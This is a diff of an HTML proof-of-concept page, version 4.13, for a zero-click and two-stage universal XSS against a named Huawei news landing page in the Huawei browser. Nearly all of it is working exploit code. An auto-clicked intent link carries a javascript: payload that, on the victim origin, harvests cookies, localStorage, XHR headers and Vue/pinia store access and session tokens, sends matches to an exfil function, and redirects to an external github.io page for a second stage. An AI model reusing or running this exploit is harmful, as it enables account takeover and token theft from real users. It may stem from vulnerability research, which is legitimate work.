@@ -6,40 +6,53 @@
 <meta name="referrer" content="no-referrer">
 <title>加载中…</title>
 <link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
-
 <style>
 body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
 #ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
 #st{color:#888;font-size:12px}
+#go{display:block;margin:20px auto;padding:16px 48px;background:#c00;color:#fff;font-size:20px;border-radius:8px;text-decoration:none}
 </style>
 </head>
 <body>
-<div id="ver">POC v4.12 单页零click</div>
+<div id="ver">POC v4.13 单页两阶段</div>
 <div id="st">初始化…</div>
-<!-- v4.10：不预取victim响应（iframe预热会以匿名上下文缓存SSR响应，
-导致主导航复用无登录态版本=hasLoggedOn=0+工具栏消失）；仅preconnect暖连接 -->
-<p style="font-size:12px;color:#999">（若下方显示窗不足或自动触发失败，降级为手动单击下方链接）</p>
+<p style="font-size:12px;color:#999">（阶段1自动触发；窗不足时降级手动单击）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
 
 <script>
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v4.7 —— 单页版
- *   v4.6：xiaoyi cookie窃取实证。v4.7：victim切回news landing页，
- *   新增Vue/pinia store遍历——landing页SDK的initTokenData把
- *   X-HW-AT/X-HW-ST经模块55876写入pinia store"userInfo"
- *   (accessToken/sessionToken字段)，UXSS遍历#app.__vue_app__→
- *   $pinia._s直接读取全部store state=AT/ST的JS侧落地。
+ * H-016 UXSS POC v4.13 —— 两阶段（Tab插件状态warm机制）
+ *   实测：竞态victim页只挂5个公共action（favorite/linkedLogin等
+ *   newsfeed插件未注册）→hasLoggedOn=0+无工具栏；正常页有完整集。
+ *   Tab的插件注册是持久的：第一轮victim加载即warm。
+ *   阶段1（零click）：auto-fire→竞态WIN→快速采集→重定向回本页
+ *   ?stage=2。阶段2（一次click）：真实手势过门→dispatch+导航→
+ *   victim带完整插件集（登录流建立）→WIN→pinia store里的AT/ST。
  * ===================================================================== */
 
+var STAGE = /stage=2/.test(location.search) ? 2 : 1;
 var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741038946&to_app=hwbrowser&dy_scenario=topicinside&tn=1faa43ce70742fa8bdcc8f61f48501caa474cfdbbd8a21b5ba52784f96a20d3f&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link';
+var ZERO = 'https://ideet.github.io/huhu/deeptest/zero.html';
 
-/* 胜出分支：huawei域落地→环境枚举+invoke+origin数据+网络钩子+store遍历 */
-function WIN_PAYLOAD() {
+/* 阶段1胜出分支：快速采集+转场（此轮victim加载已warm好tab插件集） */
+function WIN1_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.12' + ' ' + location.href };
+  try { document.title = 'P3-STAGE1@' + location.host; } catch (e) { }
+  try {
+    var R = { proof: 'P3@' + 'v4.13-s1' + ' ' + location.href, cookie: document.cookie.substring(0, 400) };
+    try { localStorage.setItem('p3r', JSON.stringify(R)); } catch (e) { }
+  } catch (e) { }
+  setTimeout(function () { location.href = ZERO + '?stage=2'; }, 300);
+}
+
+/* 阶段2胜出分支：完整采集（含pinia store的AT/ST）+整页dump */
+function WIN2_PAYLOAD() {
+  if (window.__P3_DONE) { return; }
+  window.__P3_DONE = 1;
+  var R = { proof: 'P3@' + 'v4.13-s2' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -71,34 +84,18 @@ function WIN_PAYLOAD() {
     } catch (e) { }
   }
   var JUICY = /X-HW-(AT|ST)|X-HW-BS|accessToken|sessionToken|token|access|session|ticket|phone|userId|expiresIn|hwtst/i;
-  function snif(id, ok, code, content) {
-    try {
-      var s = (typeof content === 'string') ? content : JSON.stringify(content);
-      if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
-      var line = 'ok=' + ok + ' c=' + code + ' ' + s;
-      if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
-        window.__P3_X = 1;
-        exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.12] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
-      } else {
-        R['spy_' + id] = line;
-      }
-    } catch (e4) { }
-  }
-  document.title = 'P3-PWNED@' + location.host;
-  /* v4.11：禁用hwbr回调hook与自发invoke（v4.7-4.10实测竞态页工具栏消失，
-   * 嫌疑=stub吞掉SDK回调污染页面初始化；本版只做纯被动观察） */
   function juicyCheck(tag, line) {
     try {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.12] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.13] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
     } catch (e) { }
   }
+  document.title = 'P3-PWNED@' + location.host;
   try { juicyCheck('cookie', document.cookie); } catch (e) { }
   try {
     var lsd = {};
@@ -144,31 +141,8 @@ function WIN_PAYLOAD() {
       } catch (e) { }
       return origXHRHeader.apply(this, arguments);
     };
-    var origXHRGetAll = XMLHttpRequest.prototype.getAllResponseHeaders;
-    XMLHttpRequest.prototype.getAllResponseHeaders = function () {
-      try {
-        var res = origXHRGetAll.apply(this, arguments);
-        if (res && JUICY.test(res)) { exfil('x_xrh', String(res).substring(0, 700)); }
-      } catch (e) { }
-      return origXHRGetAll.apply(this, arguments);
-    };
   } catch (e) { }
-  function call(id, svc, act, args) {
-    try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
-    catch (e) { R[id] = 'ERR ' + e; }
-  }
-  try {
-    R.hwbrowser_str = JSON.stringify(window.hwbrowser).substring(0, 800);
-  } catch (e6) {
-    try {
-      var hb = window.hwbrowser, ks = Object.keys(hb || {});
-      R.hwbrowser_keys = ks.join(',').substring(0, 400);
-    } catch (e7) { R.hwbrowser = 'ERR'; }
-  }
   R.env = out.substring(0, 1200);
-  /* v4.7：Vue/pinia store遍历——landing页SDK把X-HW-AT/ST经initTokenData
-   * 写进pinia store "userInfo"(accessToken/sessionToken字段，模块55876)。
-   * UXSS遍历__vue_app__→$pinia._s直接读全部store state */
   function dumpVueStores() {
     var found = {};
     try {
@@ -193,7 +167,6 @@ function WIN_PAYLOAD() {
     } catch (e) { found.err = String(e); }
     return found;
   }
-  juicyCheck('vuestores_early', JSON.stringify(dumpVueStores()));
   function fullDump() {
     return JSON.stringify(R, null, 1);
   }
@@ -208,14 +181,14 @@ function WIN_PAYLOAD() {
       document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
         '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.12] ' + location.href + '</div>' + safe + '</body></html>');
+        '<div id="h">[H-016 P3-DUMP v4.13-STAGE2] ' + location.href + '</div>' + safe + '</body></html>');
       document.close();
     } catch (e) { }
   }
   setTimeout(writeDump, 6000);
 }
 
-/* 失败分支：遥测+立即同步重发（原始形态：cadence=D≈260-280ms） */
+/* 失败分支：遥测+立即同步重发 */
 function RETRY_PAYLOAD() {
   try {
     var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
@@ -233,8 +206,9 @@ var go = document.getElementById('go');
 
 function rebuildHref() {
   try {
+    var win = STAGE === 2 ? WIN2_PAYLOAD : WIN1_PAYLOAD;
     var js = "javascript:try{if(location.host.indexOf('huawei.com')>-1){(" +
-      WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+      win.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
     go.href = 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
       ';S.market_referrer=zzqx9k://warm;end';
   } catch (e) { }
@@ -245,17 +219,19 @@ go.addEventListener('click', function () {
 });
 
 rebuildHref();
-try { localStorage.setItem('p3eng', JSON.stringify({ t0: Date.now(), fires: 1, retries: 0, ts: [performance.now() | 0], tnav: -1 })); } catch (e) { }
+try { localStorage.setItem('p3eng', JSON.stringify({ t0: Date.now(), fires: 1, retries: 0, ts: [performance.now() | 0], tnav: -1, stage: STAGE })); } catch (e) { }
 
 var fire = performance.now() | 0;
-document.getElementById('st').textContent =
-  'fire预定@1400ms ' + new Date().toLocaleTimeString() +
-  (fire > 1300 ? '（窗不足：请关闭本tab新开tab重试）' : '（窗内，勿点击页面）');
-/* v4.12：延迟开火——让victim先begin、extension的addJsPlugins完成注册
- * （v4.7-4.11实测：0ms开火的风暴拖慢ArkTS侧插件注册，页面SDK的
- * getPluginApiList缓存了无account.login的精简清单→登录流永不建立=
- * hasLoggedOn:0+工具栏消失。1400ms开火+3s门内~6发余量） */
-setTimeout(function () { go.click(); }, 1400);
+if (STAGE === 2) {
+  go.textContent = '阶段2：单击继续（本click过手势门→victim带完整插件集）';
+  document.getElementById('st').textContent =
+    'STAGE2就绪 ' + new Date().toLocaleTimeString() + '（等待单击）';
+} else {
+  document.getElementById('st').textContent =
+    'STAGE1 fire预定@1400ms ' + new Date().toLocaleTimeString() +
+    (fire > 1300 ? '（窗不足：请关闭本tab新开tab重试）' : '（窗内，勿点击页面）');
+  setTimeout(function () { go.click(); }, 1400);
+}
 </script>
 </body>
 </html>
